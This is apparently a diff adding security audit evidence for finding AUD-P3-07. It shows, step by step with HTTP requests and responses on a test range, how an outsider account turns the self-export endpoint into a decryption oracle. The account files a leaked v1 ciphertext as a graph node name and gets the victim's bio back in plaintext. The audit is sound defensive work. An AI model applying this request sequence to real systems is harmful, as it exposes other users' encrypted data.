@@ -1,0 +1,38 @@
+### P3-S2 (AUD-P3-07): the self-export as a decryption oracle. Range, 2026-12-03T10:51:34Z
+## 1. A v1 value, as production seals today (ENCRYPTION_WRITE_V2 off), standing in for a leaked user_profiles.bio cell of the victim
+ENCRYPTION_WRITE_V2=off python -c "import config; from services import encryption as e; print(e.encrypt('AUD-P3-CANARY-BIO', bind=e.bind('user_profiles','bio',{'user_id':'rich-user-active'})))"
+v1 ciphertext (range key, fake data): 17FPnXat2IpJSGmYo2TU3c31WYXbxRfvP89L8awryBkdSSD8s/hL8y1rvFl0   (60 chars)
+## 2. The outsider files it as a concept name in its OWN graph
+>>> POST /api/graph/sec-user-outsider/nodes   as sec-user-outsider   body: {"concept_name": "17FPnXat2IpJ…rvFl0", "course_id": "sec-course-elsewhere-cs101"}
+HTTP/1.1 200 OK
+{"node":{"id":"872be30b-9ac1-47ea-9fad-ba18e7441ad5","concept_name":"17FPnXat2IpJSGmYo2TU3c31WYXbxRfvP89L8awryBkdSSD8s/hL8y1rvFl0","course_id":"sec-course-elsewhere-cs101",…},"already_existed":false}
+graph_nodes: id | user_id | course_id | concept_name
+872be30b-9ac1-47ea-9fad-ba18e7441ad5 | sec-user-outsider | sec-course-elsewhere-cs101 | 17FPnXat2IpJSGmYo2TU3c31WYXbxRfvP89L8awryBkdSSD8s/hL8y1rvFl0
+## 3. ... and as a tutor session topic (the other plain column the finding names)
+>>> POST /api/learn/start-session   as sec-user-outsider   body: {"user_id": "sec-user-outsider", "course_id": "sec-course-elsewhere-cs101", "topic": "17FPnXat2IpJ…rvFl0"}
+HTTP/1.1 200 OK
+{"session_id":"abb85cd9-3430-4fdd-8007-db1d32e7b7ad","initial_message":"[e2e-function-model] Deterministic tutor reply: …
+(accepted; the session is lazily stored and no chat turn was sent, so it is not in the export below)
+## 4. A real v2 cell copied out of the database (the victim's user_profiles.bio as the range stores it)
+v2 cell: enc2:0:mMz5UBPuR8L9jxEjIXWE9zRUuBUPooxOR…  (91 chars)
+>>> POST /api/graph/sec-user-outsider/nodes   as sec-user-outsider   body: {"concept_name": "enc2:0:mMz5…", "course_id": "sec-course-elsewhere-cs101"}
+HTTP/1.1 200 OK
+## 5. The outsider's own export
+POST /api/profile/sec-user-outsider/export -> HTTP 200, 15493 bytes
+top-level keys: ['user', 'settings', 'roles', 'achievements', 'cosmetics', 'export_format', 'exported_at', 'tables', 'courses', 'not_included']
+every concept_name in the export:
+.tables.graph_nodes[0].concept_name = "[unreadable: does not decrypt under this server's key]"   <- the v2 cell: refused
+.tables.graph_nodes[1].concept_name = 'AUD-P3-CANARY-BIO'                                       <- the v1 cell: DECRYPTED
+.tables.graph_nodes[2].concept_name = 'Convex Loss Surfaces'
+.tables.graph_nodes[3].concept_name = 'Momentum Optimization'
+## 6. Clean up: both probe nodes deleted (delete from graph_nodes ... returning: 2 rows)
+
+### Addendum: a REAL stored cell of the victim's. Final range, db_user_scope=enforce, 2026-12-03T11:13:13Z
+(scripts/e2e-up.sh seeds before it exports ENCRYPTION_WRITE_V2=on, so every seeded encrypted cell on the range is v1,
+ the format production writes today. No synthetic ciphertext is needed.)
+select bio from user_profiles where user_id = 'rich-user-active'  ->  FSXVaDoLm/cKG9Nc…  (84 chars, no enc2: prefix)
+(stands in for a ciphertext leak: a backup, a log line, a SQL console paste. The outsider cannot read this column itself.)
+as sec-user-outsider: POST /api/graph/sec-user-outsider/nodes {"concept_name": "<that cell>", "course_id": "sec-course-elsewhere-cs101"} -> 200
+as sec-user-outsider: POST /api/profile/sec-user-outsider/export -> 200, 3694 bytes
+  .tables.graph_nodes[0].concept_name = 'Bio. SECCANARY-profile-bio-1d39b715'      <- the victim's bio, in the clear
+(the probe node deleted afterwards)
